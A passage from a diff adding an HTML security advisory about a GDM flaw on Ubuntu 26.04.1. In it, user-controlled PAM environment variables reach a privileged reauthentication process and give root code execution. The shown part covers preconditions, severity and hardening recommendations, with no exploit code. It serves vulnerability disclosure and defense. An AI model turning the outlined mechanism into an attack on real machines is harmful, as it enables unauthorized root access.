+<p>The precondition is one graphical login after the file is planted. That login is the account owner's own ordinary login; the attacker does not need the password for the trigger. If malware already runs as the user, it can plant the file and wait for the next login, or enable the payload for a reboot. A machine with no GDM graphical session (for example a headless SSH-only host) does not meet the precondition.</p>
+<p><strong>Severity: Critical.</strong> A default desktop configuration lets an unprivileged local user obtain root code execution with no authentication, using a persistent user-owned file and a public D-Bus method. The one-login delay is a reliability constraint for an attacker, not a privilege barrier.</p>
+<h2 id="recommendation">Recommendation</h2>
+<ol>
+<li><strong>Never pass <code>pam_getenvlist()</code> to a privileged <code>exec</code>.</strong> Spawn the nested reauthentication worker with the minimal environment already used by the frozen-session path (<code>g_get_environ()</code>), or with an explicit allow-list of safe names. The environment should be built at spawn time, not copied from the outer session.</li>
+<li><strong>Strip loader- and PAM-sensitive variables.</strong> Before any privileged <code>g_spawn</code>, remove <code>LD_*</code>, <code>GCONV_PATH</code>, <code>LOCPATH</code>, <code>PATH</code>, <code>XDG_*</code>, <code>PAM_*</code>, <code>GDM_*</code>, <code>NSS_*</code>, and language/<code>GCONV</code> overrides. Reject rather than silently rewrite an environment that contains them.</li>
+<li><strong>Remove <code>pam_env user_readenv=1</code> in GDM stacks.</strong> If user-read environment must remain for compatibility, make <code>pam_env</code> refuse loader-sensitive names at parse time and log the rejection. Upstream has deprecated the option; the Ubuntu delta that keeps it is the enabling condition here.</li>
+<li><strong>Allow-list reauthentication services and users.</strong> Permit only the password stack (and any explicitly supported fingerprint/smartcard stack) and require the authenticated username to match the session owner. Never allow <code>gdm-autologin</code> or <code>gdm-launch-environment</code> in reauthentication.</li>
+</ol>
+<footer class="doc-foot">
+  <span>Matko Zlatić (Hexxit) · 2026-11-01</span>
+  <span>Ubuntu 26.04.1 LTS</span>
+</footer>
+</main>
+</body>
+</html>
